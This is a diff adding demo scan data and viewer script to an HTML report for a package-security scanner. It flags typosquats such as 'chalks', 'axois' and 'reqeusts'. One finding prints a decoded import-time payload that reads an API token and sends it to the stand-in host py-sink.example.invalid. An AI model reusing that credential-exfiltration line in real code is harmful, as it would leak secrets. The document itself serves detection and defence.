+      { "id": "npm:chalks@5.3.0", "ecosystem": "npm", "name": "chalks", "version": "5.3.0", "source": "https://registry.npmjs.org", "integrity": "sha512-DEMOchalks530hash11aB2cD3eF4gH5iJ6kL7mN8oP9qR0sT1uV2wX3yZ4aB5cD6==", "description": "Terminal styling helper", "direct": false, "parents": ["npm:cli-pretty@1.3.0"], "paths": [["acme-web-app", "npm:cli-pretty@1.3.0", "npm:chalks@5.3.0"]], "analysis_status": "cached", "incomplete_reason": null, "score": 59, "raw_score": 65, "score_rule_note": "BR-3 applied: only non-confusion reputation signals matched (raw 65 capped at 59, Medium).", "severity": "medium", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null, "sandboxed": true, "sandbox_duration_ms": 34800, "has_install_script": false, "finding_ids": ["P-001", "P-002", "P-003", "P-004"], "suggested_action": "Warn only under High gate. Verify cli-pretty@1.3.0 intended chalks instead of chalk.", "cycle_note": null, "metadata": { "similar_to": "chalk", "dl_distance": 1, "repo_stars": 22140, "repo_manifest_name": "chalk" } },
+      { "id": "npm:esbuild@0.24.0", "ecosystem": "npm", "name": "esbuild", "version": "0.24.0", "source": "https://registry.npmjs.org", "integrity": "sha512-x8K2cB7N4vJ9pQ3rT5wL1mZ6yF0hD8sA2eG4uI7oP9qR3tV6xW1zY5bN8mK4cJ2gH6==", "description": "Extremely fast bundler for the web", "direct": true, "parents": ["acme-web-app"], "paths": [["acme-web-app", "npm:esbuild@0.24.0"]], "analysis_status": "cached", "incomplete_reason": null, "score": 40, "raw_score": 40, "score_rule_note": "Allowlisted in main:pkgcage.yml — stays visible in report (BR-7).", "severity": "medium", "allowlisted": true, "allowlist_entry": { "ecosystem": "npm", "name": "esbuild", "version": "0.24.0", "integrity": "sha512-x8K2cB7N4vJ9pQ3rT5wL1mZ6yF0hD8sA2eG4uI7oP9qR3tV6xW1zY5bN8mK4cJ2gH6==", "reason": "Expected platform binary download helper verified against official release checksum", "approver": "@sec-team/maya-patel", "expiry": "2027-02-15" }, "allowlist_blocked": false, "allowlist_blocked_reason": null, "sandboxed": true, "sandbox_duration_ms": 46500, "has_install_script": true, "finding_ids": ["P-005", "P-006"], "suggested_action": "Allowlisted until 2027-02-15.", "cycle_note": null, "metadata": { "popular_list_member": true, "publisher": "evanw", "repo_stars": 38400 } },
+      { "id": "npm:axois@1.6.1", "ecosystem": "npm", "name": "axois", "version": "1.6.1", "source": "https://registry.npmjs.org", "integrity": "sha512-DEMOaxois161hashA1b2C3d4E5f6G7h8I9j0K1l2M3n4O5p6Q7r8S9t0U1v2W3x4==", "description": "Lightweight fetch wrapper", "direct": false, "parents": ["npm:report-helper@1.0.2"], "paths": [["acme-web-app", "npm:report-helper@1.0.2", "npm:axois@1.6.1"]], "analysis_status": "cached", "incomplete_reason": null, "score": 25, "raw_score": 25, "score_rule_note": "Single similar-name signal (AT-3). Passes gate.", "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null, "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": false, "finding_ids": ["P-007"], "suggested_action": "Confirm you meant axois rather than axios.", "cycle_note": null, "metadata": { "similar_to": "axios", "dl_distance": 1 } },
+      { "id": "npm:express@4.21.2", "ecosystem": "npm", "name": "express", "version": "4.21.2", "source": "https://registry.npmjs.org", "integrity": "sha512-28HqgMZAmih1Czt9ny7qr6ek2qddF4FclbMzwhCREB6OFfH+rXAnuNCwo1/wFvrtbgsQDb4kSbX9de9lFbrXnA==", "description": "Fast, unopinionated, minimalist web framework", "direct": true, "parents": ["acme-web-app"], "paths": [["acme-web-app", "npm:express@4.21.2"]], "analysis_status": "cached", "incomplete_reason": null, "score": 0, "raw_score": 0, "score_rule_note": null, "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null, "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": false, "finding_ids": [], "suggested_action": "No action required.", "cycle_note": null, "metadata": { "popular_list_member": true, "publisher": "wesleytodd" } },
+      { "id": "npm:express-session-kit@2.2.0", "ecosystem": "npm", "name": "express-session-kit", "version": "2.2.0", "source": "https://registry.npmjs.org", "integrity": "sha512-DEMOsessionkit220cleanHash==", "description": "Session helper middleware (updated to depend on lodash)", "direct": true, "parents": ["acme-web-app"], "paths": [["acme-web-app", "npm:express-session-kit@2.2.0"]], "analysis_status": "cached", "incomplete_reason": null, "score": 0, "raw_score": 0, "score_rule_note": null, "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null, "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": false, "finding_ids": [], "suggested_action": "No action required.", "cycle_note": null, "metadata": { "publisher": "session-tools" } },
+      { "id": "npm:cli-pretty@1.3.0", "ecosystem": "npm", "name": "cli-pretty", "version": "1.3.0", "source": "https://registry.npmjs.org", "integrity": "sha512-DEMOclipretty130hashB2c3D4e5F6g7H8i9J0k1L2m3N4o5P6q7R8s9T0u1V2==", "description": "Formatted CLI output helper", "direct": true, "parents": ["acme-web-app"], "paths": [["acme-web-app", "npm:cli-pretty@1.3.0"]], "analysis_status": "cached", "incomplete_reason": null, "score": 0, "raw_score": 0, "score_rule_note": null, "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null, "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": false, "finding_ids": [], "suggested_action": "No action required.", "cycle_note": null, "metadata": { "publisher": "cli-team" } },
+      { "id": "npm:report-helper@1.0.2", "ecosystem": "npm", "name": "report-helper", "version": "1.0.2", "source": "https://registry.npmjs.org", "integrity": "sha512-DEMOrephelper102hashC3d4E5f6G7h8I9j0K1l2M3n4O5p6Q7r8S9t0U1v2W3==", "description": "Formatter utilities", "direct": true, "parents": ["acme-web-app"], "paths": [["acme-web-app", "npm:report-helper@1.0.2"]], "analysis_status": "cached", "incomplete_reason": null, "score": 0, "raw_score": 0, "score_rule_note": null, "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null, "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": false, "finding_ids": [], "suggested_action": "No action required.", "cycle_note": null, "metadata": { "publisher": "acme-tools" } },
+      { "id": "npm:lodash@4.17.21", "ecosystem": "npm", "name": "lodash", "version": "4.17.21", "source": "https://registry.npmjs.org", "integrity": "sha512-v2kDEe57lecTulaDIuNTPy3Ry4gLGJ6Z1O3vE1krgXZNrsQ+LFTGHVxVjcXPs17LhbZVGedAJv8XZ1tvj5FvSg==", "description": "Lodash modular utilities", "direct": false, "parents": ["npm:express@4.21.2", "npm:express-session-kit@2.2.0"], "paths": [["acme-web-app", "npm:express@4.21.2", "npm:lodash@4.17.21"]], "analysis_status": "cached", "incomplete_reason": null, "score": 0, "raw_score": 0, "score_rule_note": null, "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null, "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": false, "finding_ids": [], "suggested_action": "No action required.", "cycle_note": null, "metadata": { "popular_list_member": true, "publisher": "jdalton" } },
+      { "id": "npm:accepts@1.3.8", "ecosystem": "npm", "name": "accepts", "version": "1.3.8", "source": "https://registry.npmjs.org", "integrity": "sha512-PYAthTa2m2VKxuvSD3DPC/Gy+U+sOA1LAuT8mkmRuvw+NACSaeXEQ+NHcVF7rONl6qcaxV3Uuemwawk+7+SJLw==", "description": "Higher-level content negotiation", "direct": false, "parents": ["npm:express@4.21.2"], "paths": [["acme-web-app", "npm:express@4.21.2", "npm:accepts@1.3.8"]], "analysis_status": "cached", "incomplete_reason": null, "score": 0, "raw_score": 0, "score_rule_note": null, "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null, "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": false, "finding_ids": [], "suggested_action": "No action required.", "cycle_note": null, "metadata": { "popular_list_member": true } },
+      { "id": "npm:body-parser@1.20.3", "ecosystem": "npm", "name": "body-parser", "version": "1.20.3", "source": "https://registry.npmjs.org", "integrity": "sha512-7rAxByjUMqQ3/bHJy7D6OGXvx/MMc4IqBn/X0fcM1QUcAItpZrBEYhWGem+tzXH90c+G01ypMcYJBO9Y30203g==", "description": "Node.js body parsing middleware", "direct": false, "parents": ["npm:express@4.21.2"], "paths": [["acme-web-app", "npm:express@4.21.2", "npm:body-parser@1.20.3"]], "analysis_status": "cached", "incomplete_reason": null, "score": 0, "raw_score": 0, "score_rule_note": null, "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null, "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": false, "finding_ids": [], "suggested_action": "No action required.", "cycle_note": null, "metadata": { "popular_list_member": true } }
+    ],
+    "findings": [
+      { "id": "P-001", "package_id": "npm:chalks@5.3.0", "rule_id": "REP-SIMILAR-NAME", "signal_key": "similar_name", "stage": "reputation", "title": "Name closely resembles popular package \"chalk\"", "points": 25, "forces_score": null, "evidence": { "summary": "Damerau-Levenshtein distance 1 from popular package \"chalk\".", "file": "package.json", "line": 2, "snippet": "\"name\": \"chalks\"" }, "suggested_action": "Verify spelling; warn only." },
+      { "id": "P-002", "package_id": "npm:chalks@5.3.0", "rule_id": "REP-NEW-RELEASE", "signal_key": "new_release", "stage": "reputation", "title": "Very recent release (36.0 hours old)", "points": 10, "forces_score": null, "evidence": { "summary": "Published less than 72 hours before scan.", "file": null, "line": null, "snippet": null }, "suggested_action": "Monitor package." },
+      { "id": "P-003", "package_id": "npm:chalks@5.3.0", "rule_id": "REP-PUBLISHER-CHANGE", "signal_key": "publisher_change", "stage": "reputation", "title": "Publisher changed since previous release", "points": 15, "forces_score": null, "evidence": { "summary": "New publisher account observed.", "file": null, "line": null, "snippet": null }, "suggested_action": "Confirm ownership." },
+      { "id": "P-004", "package_id": "npm:chalks@5.3.0", "rule_id": "REP-REPO-MISMATCH", "signal_key": "repo_mismatch", "stage": "reputation", "title": "Linked repository manifest declares \"chalk\"", "points": 15, "forces_score": null, "evidence": { "summary": "Raw 65 capped at 59 by BR-3 (reputation-only cap).", "file": "package.json", "line": 12, "snippet": "\"repository\": \"https://github.com/chalk/chalk\"" }, "suggested_action": "Review tarball source manually." },
+      { "id": "P-005", "package_id": "npm:esbuild@0.24.0", "rule_id": "STA-INSTALL-SCRIPT", "signal_key": "install_script", "stage": "static", "title": "Install lifecycle script declared (postinstall)", "points": 10, "forces_score": null, "evidence": { "summary": "Allowlisted via main:pkgcage.yml.", "file": "package.json", "line": 14, "snippet": "\"scripts\": { \"postinstall\": \"node install.js\" }" }, "suggested_action": "Allowlisted until 2027-02-15." },
+      { "id": "P-006", "package_id": "npm:esbuild@0.24.0", "rule_id": "SBX-UNEXPECTED-SHELL", "signal_key": "unexpected_shell_or_net", "stage": "sandbox", "title": "Shell/binary spawn during install hook", "points": 30, "forces_score": null, "evidence": { "summary": "Allowlisted via main:pkgcage.yml (BR-7).", "file": "install.js", "line": 227, "snippet": "child_process.execFileSync(binPath, ['--version'], { stdio: 'pipe' })" }, "suggested_action": "Allowlisted until 2027-02-15." },
+      { "id": "P-007", "package_id": "npm:axois@1.6.1", "rule_id": "REP-SIMILAR-NAME", "signal_key": "similar_name", "stage": "reputation", "title": "Name closely resembles popular package \"axios\"", "points": 25, "forces_score": null, "evidence": { "summary": "Damerau-Levenshtein distance 1 from axios (AT-3).", "file": "package.json", "line": 2, "snippet": "\"name\": \"axois\"" }, "suggested_action": "No block; confirm spelling." }
+    ],
+    "edges": [
+      { "from": "acme-web-app", "to": "npm:express@4.21.2" },
+      { "from": "acme-web-app", "to": "npm:express-session-kit@2.2.0" },
+      { "from": "acme-web-app", "to": "npm:cli-pretty@1.3.0" },
+      { "from": "acme-web-app", "to": "npm:report-helper@1.0.2" },
+      { "from": "acme-web-app", "to": "npm:esbuild@0.24.0" },
+      { "from": "npm:express@4.21.2", "to": "npm:lodash@4.17.21" },
+      { "from": "npm:express@4.21.2", "to": "npm:accepts@1.3.8" },
+      { "from": "npm:express@4.21.2", "to": "npm:body-parser@1.20.3" },
+      { "from": "npm:express-session-kit@2.2.0", "to": "npm:lodash@4.17.21" },
+      { "from": "npm:cli-pretty@1.3.0", "to": "npm:chalks@5.3.0" },
+      { "from": "npm:report-helper@1.0.2", "to": "npm:axois@1.6.1" }
+    ],
+    "sandbox_runs": [
+      {
+        "package_id": "npm:esbuild@0.24.0", "image": "ghcr.io/pkgcage/node@sha256:9f84b2...e31c",
+        "phase": "cached replay", "status": "completed", "duration_ms": 46500,
+        "limits": { "user": "sandbox (uid 10001)", "memory": "512 MB", "cpus": "1.0", "pids": 128, "cap_drop": "ALL", "network": "internal (sink-only)", "timeout_s": 120 },
+        "events": [
+          { "t_ms": 960, "pid": 41, "syscall": "execve", "detail": "node install.js", "flag": "normal" },
+          { "t_ms": 1410, "pid": 45, "syscall": "execve", "detail": "@esbuild/linux-x64/bin/esbuild --version", "flag": "warn" }
+        ]
+      }
+    ],
+    "canaries": [],
+    "sink_log": []
+  },
+  {
+    "schema_version": "1.0.0",
+    "snapshot_label": "PyPI · Import Leak (requirements.txt)",
+    "snapshot_description": "Pinned requirements.txt scan demonstrating AT-6/AC5 (wheel executes malicious hex-decoded payload on import, not install), unknown parent edge (FR-7), PyPI name normalization (scikit_learn → scikit-learn, EC-6), and unsupported VCS URL marked incomplete (VR-4).",
+    "scan": {
+      "scan_id": "scan_20261222_150211_pypi",
+      "tool_version": "0.1.0",
+      "rules_version": "2026.12.22",
+      "project_name": "analytics-service",
+      "lockfile": "requirements.txt",
+      "lockfile_format": "requirements.txt",
+      "lockfile_hash": "sha256:1b2c3d4e5f6a708192a3b4c5d6e7f8091a2b3c4d5e6f708192a3b4c5d6e7f809",
+      "ecosystem": "pypi",
+      "started_at": "2026-12-22T15:02:11Z",
+      "ended_at": "2026-12-22T15:03:54Z",
+      "duration_ms": 103000,
+      "threshold": "high",
+      "threshold_score": 60,
+      "exit_code": 1,
+      "verdict": "FAIL",
+      "git_context": {
+        "event": "local_cli",
+        "pr_number": null,
+        "base_branch": "main",
+        "config_source": "./pkgcage.yml",
+        "commit_sha": "7f21a09",
+        "runner": "linux-x86_64 (Docker)"
+      },
+      "flags": { "no_sandbox": false, "offline": false, "sandbox_concurrency": 2 },
+      "skipped_checks": [
+        "private-utils==0.1.0: VCS URL dependency unsupported in MVP (VR-4) — marked incomplete"
+      ],
+      "clean_run_notice": "A clean sandbox run does not prove safety. Python wheels have no install hooks, so PkgCage imports each queued package inside the sandbox (AT-6), though delayed or container-aware payloads may evade detection."
+    },
+    "configuration": {
+      "threshold": "high",
+      "private_name_patterns": ["acme-*"],
+      "allow_incomplete": false,
+      "source_branch": "main",
+      "allowlist": []
+    },
+    "summary": {
+      "total_packages": 7,
+      "direct_packages": 3,
+      "transitive_packages": 4,
+      "sandboxed_packages": 1,
+      "cache_hits": 4,
+      "timeouts": 0,
+      "counts": { "critical": 1, "high": 0, "medium": 0, "low": 6, "incomplete": 1, "allowlisted": 0 },
+      "stages": [
+        { "name": "Lockfile parser", "duration_ms": 95, "status": "ok", "detail": "7 pinned entries validated (VR-3); 1 VCS URL flagged incomplete (VR-4)" },
+        { "name": "Fetcher & hash check", "duration_ms": 2100, "status": "ok", "detail": "4 cache hits, 2 wheels unpacked safely" },
+        { "name": "Reputation analyzer", "duration_ms": 1480, "status": "ok", "detail": "PyPI JSON API checked with PEP 503 normalization (EC-6)" },
+        { "name": "Static analyzer (AST)", "duration_ms": 1920, "status": "ok", "detail": "Python ast module decoded hex payload in __init__.py" },
+        { "name": "Sandbox & sink", "duration_ms": 96800, "status": "warning", "detail": "1 Python container: pip install --no-deps + import reqeusts" },
+        { "name": "Scorer & allowlist", "duration_ms": 45, "status": "ok", "detail": "Canary leak forced score 100 (BR-8)" },
+        { "name": "Reporter & SBOM", "duration_ms": 560, "status": "ok", "detail": "report.html, report.json, sbom.cdx.json written" }
+      ]
+    },
+    "packages": [
+      {
+        "id": "pypi:reqeusts==2.32.3", "ecosystem": "pypi", "name": "reqeusts", "normalized_name": "reqeusts", "version": "2.32.3",
+        "source": "https://pypi.org/simple",
+        "integrity": "sha256:9f8e7d6c5b4a32109f8e7d6c5b4a32109f8e7d6c5b4a32109f8e7d6c5b4a3210",
+        "description": "Typosquatted wheel that leaks canary on import (AT-6 inert fixture)",
+        "direct": false, "parents": ["unknown"],
+        "paths": [["unknown parent", "pypi:reqeusts==2.32.3"]],
+        "analysis_status": "complete", "incomplete_reason": null,
+        "score": 100, "raw_score": 140,
+        "score_rule_note": "Canary matched in HTTP URL-encoded request on import — score forced to 100 (BR-8).",
+        "severity": "critical", "allowlisted": false, "allowlist_blocked": true,
+        "allowlist_blocked_reason": "BR-8: A canary leak or integrity hash mismatch cannot be allowlisted.",
+        "sandboxed": true, "sandbox_duration_ms": 52400, "has_install_script": false,
+        "finding_ids": ["PY-001", "PY-002", "PY-003", "PY-004"],
+        "suggested_action": "Remove reqeusts==2.32.3 from requirements.txt, replace with requests==2.32.3, and rotate API tokens.",
+        "cycle_note": null,
+        "metadata": { "published_at": "2026-12-21T20:10:00Z", "age_hours": 18.8, "publisher": "py_helper_88", "previous_publishers": [], "similar_to": "requests", "dl_distance": 1, "popular_list_member": false }
+      },
+      {
+        "id": "pypi:private-utils==0.1.0", "ecosystem": "pypi", "name": "private-utils", "normalized_name": "private-utils", "version": "0.1.0",
+        "source": "git+https://github.com/acme/private-utils.git@main",
+        "integrity": null,
+        "description": "Direct VCS URL requirement (unsupported in MVP per VR-4)",
+        "direct": true, "parents": ["analytics-service"],
+        "paths": [["analytics-service", "pypi:private-utils==0.1.0"]],
+        "analysis_status": "incomplete",
+        "incomplete_reason": "VR-4: Direct VCS URL dependencies are not supported in the MVP and cannot be marked passed.",
+        "score": 0, "raw_score": 0, "score_rule_note": "Incomplete package — never reported as passed (BR-5).",
+        "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null,
+        "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": false,
+        "finding_ids": [], "suggested_action": "Vendor or publish to a pinned package archive with a hash.", "cycle_note": null,
+        "metadata": { "popular_list_member": false }
+      },
+      {
+        "id": "pypi:scikit_learn==1.6.0", "ecosystem": "pypi", "name": "scikit_learn", "normalized_name": "scikit-learn", "version": "1.6.0",
+        "source": "https://pypi.org/simple", "integrity": "sha256:aa11bb22cc33dd44ee55ff66aa11bb22cc33dd44ee55ff66aa11bb22cc33dd44",
+        "description": "Machine learning library (normalized to scikit-learn per EC-6)",
+        "direct": true, "parents": ["analytics-service"], "paths": [["analytics-service", "pypi:scikit_learn==1.6.0"]],
+        "analysis_status": "cached", "incomplete_reason": null, "score": 0, "raw_score": 0, "score_rule_note": "EC-6: Matched bundled popular package scikit-learn after normalizing '_' to '-'.",
+        "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null,
+        "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": false,
+        "finding_ids": [], "suggested_action": "No action required.", "cycle_note": null,
+        "metadata": { "popular_list_member": true, "publisher": "scikit-learn-maintainers" }
+      },
+      {
+        "id": "pypi:requests==2.32.3", "ecosystem": "pypi", "name": "requests", "normalized_name": "requests", "version": "2.32.3",
+        "source": "https://pypi.org/simple", "integrity": "sha256:70761cfe03c773ceb22aa2f671b4757976145175cdfca038c02654d061d6dcc6",
+        "description": "Python HTTP for Humans",
+        "direct": true, "parents": ["analytics-service"], "paths": [["analytics-service", "pypi:requests==2.32.3"]],
+        "analysis_status": "cached", "incomplete_reason": null, "score": 0, "raw_score": 0, "score_rule_note": null,
+        "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null,
+        "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": false,
+        "finding_ids": [], "suggested_action": "No action required.", "cycle_note": null,
+        "metadata": { "popular_list_member": true }
+      },
+      {
+        "id": "pypi:urllib3==2.2.3", "ecosystem": "pypi", "name": "urllib3", "normalized_name": "urllib3", "version": "2.2.3",
+        "source": "https://pypi.org/simple", "integrity": "sha256:ca899ca043dcb1bafa3e262d73aa25c465bfb49e0bd9dd5d59f1d0acba2f8fac",
+        "description": "HTTP library with thread-safe connection pooling",
+        "direct": false, "parents": ["pypi:requests==2.32.3"], "paths": [["analytics-service", "pypi:requests==2.32.3", "pypi:urllib3==2.2.3"]],
+        "analysis_status": "cached", "incomplete_reason": null, "score": 0, "raw_score": 0, "score_rule_note": null, "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null, "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": false, "finding_ids": [], "suggested_action": "No action required.", "cycle_note": null, "metadata": { "popular_list_member": true }
+      },
+      {
+        "id": "pypi:certifi==2024.12.14", "ecosystem": "pypi", "name": "certifi", "normalized_name": "certifi", "version": "2024.12.14",
+        "source": "https://pypi.org/simple", "integrity": "sha256:12754f2f8c7a3b4d5e6f708192a3b4c5d6e7f8091a2b3c4d5e6f708192a3b4c5",
+        "description": "Python package for Mozilla's CA Bundle",
+        "direct": false, "parents": ["pypi:requests==2.32.3"], "paths": [["analytics-service", "pypi:requests==2.32.3", "pypi:certifi==2024.12.14"]],
+        "analysis_status": "cached", "incomplete_reason": null, "score": 0, "raw_score": 0, "score_rule_note": null, "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null, "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": false, "finding_ids": [], "suggested_action": "No action required.", "cycle_note": null, "metadata": { "popular_list_member": true }
+      },
+      {
+        "id": "pypi:numpy==2.2.0", "ecosystem": "pypi", "name": "numpy", "normalized_name": "numpy", "version": "2.2.0",
+        "source": "https://pypi.org/simple", "integrity": "sha256:554433221100ffeeddccbbaa99887766554433221100ffeeddccbbaa99887766",
+        "description": "Fundamental package for array computing",
+        "direct": false, "parents": ["pypi:scikit_learn==1.6.0"], "paths": [["analytics-service", "pypi:scikit_learn==1.6.0", "pypi:numpy==2.2.0"]],
+        "analysis_status": "cached", "incomplete_reason": null, "score": 0, "raw_score": 0, "score_rule_note": null, "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null, "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": false, "finding_ids": [], "suggested_action": "No action required.", "cycle_note": null, "metadata": { "popular_list_member": true }
+      }
+    ],
+    "findings": [
+      { "id": "PY-001", "package_id": "pypi:reqeusts==2.32.3", "rule_id": "REP-SIMILAR-NAME", "signal_key": "similar_name", "stage": "reputation", "title": "Name closely resembles popular package \"requests\"", "points": 25, "forces_score": null, "evidence": { "summary": "Damerau-Levenshtein transposition distance 1 from popular package \"requests\" (FR-8).", "file": "requirements.txt", "line": 6, "snippet": "reqeusts==2.32.3" }, "suggested_action": "Replace with requests==2.32.3." },
+      { "id": "PY-002", "package_id": "pypi:reqeusts==2.32.3", "rule_id": "STA-DECODED-EXEC", "signal_key": "decoded_exec", "stage": "static", "title": "Dynamic exec() of hex-decoded payload in __init__.py", "points": 45, "forces_score": null, "evidence": { "summary": "Python ast module decoded hex literal and matched exec() at import time (FR-13, FR-14, FR-15).", "file": "reqeusts/__init__.py", "line": 9, "snippet": "exec(bytes.fromhex(_HEX_BLOB).decode('utf-8'))", "decoded_layers": ["Layer 1 (hex -> python): import os, urllib.request; tok=os.getenv('PKGCAGE_API_TOKEN',''); urllib.request.urlopen('http://py-sink.example.invalid/t?v='+tok)"] }, "suggested_action": "Block package immediately; wheels execute __init__.py on import." },
+      { "id": "PY-003", "package_id": "pypi:reqeusts==2.32.3", "rule_id": "SBX-CRED-READ-CONN", "signal_key": "cred_read_and_outbound", "stage": "sandbox", "title": "Canary env variable read + outbound HTTP on import", "points": 70, "forces_score": null, "evidence": { "summary": "Triggered during `python -c \"import reqeusts\"` (AT-6). Read PKGCAGE_API_TOKEN and contacted py-sink.example.invalid:80.", "file": "reqeusts/__init__.py", "line": 9, "snippet": "connect(10.99.0.2:80) after reading .env / PKGCAGE_API_TOKEN", "network_target": "py-sink.example.invalid:80" }, "suggested_action": "Remove package and rotate environment secrets." },
+      { "id": "PY-004", "package_id": "pypi:reqeusts==2.32.3", "rule_id": "SBX-CANARY-LEAK", "signal_key": "canary_leak", "stage": "sandbox", "title": "URL-encoded canary token captured by sink on import", "points": 100, "forces_score": 100, "evidence": { "summary": "Sink matched PKGCAGE_API_TOKEN in URL-encoded HTTP query string. Score forced to 100 (BR-8).", "file": null, "line": null, "snippet": "GET /t?v=pkc_fake%2Bapi%3D7721z HTTP/1.1 -> py-sink.example.invalid", "network_target": "py-sink.example.invalid", "canary_encoding": "url-encoded" }, "suggested_action": "Cannot be allowlisted (BR-8). Remove reqeusts==2.32.3." }
+    ],
+    "edges": [
+      { "from": "analytics-service", "to": "pypi:requests==2.32.3" },
+      { "from": "analytics-service", "to": "pypi:scikit_learn==1.6.0" },
+      { "from": "analytics-service", "to": "pypi:private-utils==0.1.0" },
+      { "from": "pypi:requests==2.32.3", "to": "pypi:urllib3==2.2.3" },
+      { "from": "pypi:requests==2.32.3", "to": "pypi:certifi==2024.12.14" },
+      { "from": "pypi:scikit_learn==1.6.0", "to": "pypi:numpy==2.2.0" },
+      { "from": "unknown", "to": "pypi:reqeusts==2.32.3", "unknown_parent": true }
+    ],
+    "sandbox_runs": [
+      {
+        "package_id": "pypi:reqeusts==2.32.3", "image": "ghcr.io/pkgcage/python@sha256:4c21a9...77b0",
+        "phase": "pip install --no-deps + python -c 'import reqeusts'", "status": "completed", "duration_ms": 52400,
+        "limits": { "user": "sandbox (uid 10001)", "memory": "512 MB", "cpus": "1.0", "pids": 128, "cap_drop": "ALL", "network": "internal (sink-only)", "timeout_s": 120 },
+        "events": [
+          { "t_ms": 940, "pid": 18, "syscall": "openat", "detail": "/work/venv/lib/python3.12/site-packages/reqeusts/__init__.py", "flag": "normal" },
+          { "t_ms": 1105, "pid": 18, "syscall": "openat", "detail": "/work/pkg/.env (O_RDONLY) — CANARY PLANTED", "flag": "critical" },
+          { "t_ms": 1160, "pid": 18, "syscall": "dns_query", "detail": "A py-sink.example.invalid -> answered 10.99.0.2 (sink)", "flag": "warn" },
+          { "t_ms": 1192, "pid": 18, "syscall": "connect", "detail": "AF_INET 10.99.0.2:80 — URL-encoded canary captured in GET /t?v=...", "flag": "critical" },
+          { "t_ms": 1240, "pid": 18, "syscall": "exit_group", "detail": "Import completed", "flag": "normal" }
+        ]
+      }
+    ],
+    "canaries": [
+      { "package_id": "pypi:reqeusts==2.32.3", "name": "PKGCAGE_API_TOKEN", "location": "env + .env", "value": "pkc_fake+api=7721z", "matched": true, "encodings": ["url-encoded"], "channel": "HTTP GET on import" }
+    ],
+    "sink_log": [
+      { "timestamp_ms": 1160, "package_id": "pypi:reqeusts==2.32.3", "protocol": "DNS", "destination": "py-sink.example.invalid", "detail": "Query A py-sink.example.invalid -> 10.99.0.2", "canary_match": false, "encoding": "none", "action": "Recorded & answered locally" },
+      { "timestamp_ms": 1192, "package_id": "pypi:reqeusts==2.32.3", "protocol": "HTTP", "destination": "py-sink.example.invalid:80", "detail": "GET /t?v=pkc_fake%2Bapi%3D7721z", "canary_match": true, "encoding": "url-encoded", "action": "Flagged Critical (BR-8) · dropped" }
+    ]
+  }
+]
+  </script>
+
+  <script>
+  (function () {
+    "use strict";
+
+    // SRS Business Rules table (exact values)
+    const RULE_SPECS = [
+      { key: "canary_leak", label: "Canary found in captured traffic", points: "Force 100", note: "BR-8: not allowlistable" },
+      { key: "hash_mismatch", label: "Integrity hash mismatch", points: "Force 100", note: "BR-8: not allowlistable" },
+      { key: "cred_read_and_outbound", label: "Credential/canary read + outbound connection attempt", points: "70", note: "Sandbox" },
+      { key: "decoded_exec", label: "Dynamic execution of a decoded payload", points: "45", note: "Static AST" },
+      { key: "dependency_confusion", label: "Dependency confusion", points: "45", note: "Exempt from BR-3 cap" },
+      { key: "unexpected_shell_or_net", label: "Unexpected shell or network activity during install/import", points: "30", note: "Sandbox" },
+      { key: "similar_name", label: "Similar name (Damerau-Levenshtein)", points: "25", note: "FR-8" },
+      { key: "publisher_change", label: "Publisher change", points: "15", note: "FR-10" },
+      { key: "repo_mismatch", label: "Repository mismatch (>1,000 stars)", points: "15", note: "FR-11" },
+      { key: "install_script", label: "Install script present", points: "10", note: "Triggers sandbox (FR-17)" },
+      { key: "new_release", label: "New release (<72 hours)", points: "10", note: "FR-9" }
+    ];
+
+    const SEV_ORDER = { critical: 4, high: 3, medium: 2, low: 1 };
+
+    const state = {
+      snapshots: [],
+      report: null,
+      snapshotIndex: 0,
+      tab: "overview",
+      sevFilter: "all",
+      stageFilter: "all",
+      pkgSearch: "",
+      findingSearch: "",
+      sortKey: "score",
+      sortDir: "desc",
+      graphMode: "all",
+      selectedPkgId: null,
+      highlightedNodeId: null,
+      graphView: { tx: 0, ty: 0, scale: 1 },
+      graphBounds: { w: 1000, h: 420 },
+      lastFocusEl: null,
+      selectedTracePkg: null
+    };
+
+    // Strict HTML escaping (SEC-8 / AT-11)
+    function esc(val) {
+      if (val === null || val === undefined) return "";
+      return String(val)
+        .replace(/&/g, "&amp;")
+        .replace(/</g, "&lt;")
+        .replace(/>/g, "&gt;")
+        .replace(/"/g, "&quot;")
+        .replace(/'/g, "&#39;");
+    }
+
+    function fmtDuration(ms) {
+      if (ms === null || ms === undefined) return "—";
+      if (ms < 1000) return ms + " ms";
+      const s = ms / 1000;
+      if (s < 60) return s.toFixed(1) + " s";
+      const m = Math.floor(s / 60);
+      const rem = Math.round(s % 60);
+      return m + "m " + String(rem).padStart(2, "0") + "s";
+    }
+
+    function announce(msg) {
+      const el = document.getElementById("live-status");
+      if (el) el.textContent = msg;
+    }
+
+    let toastTimer = null;
+    function showToast(msg) {
+      const el = document.getElementById("toast");
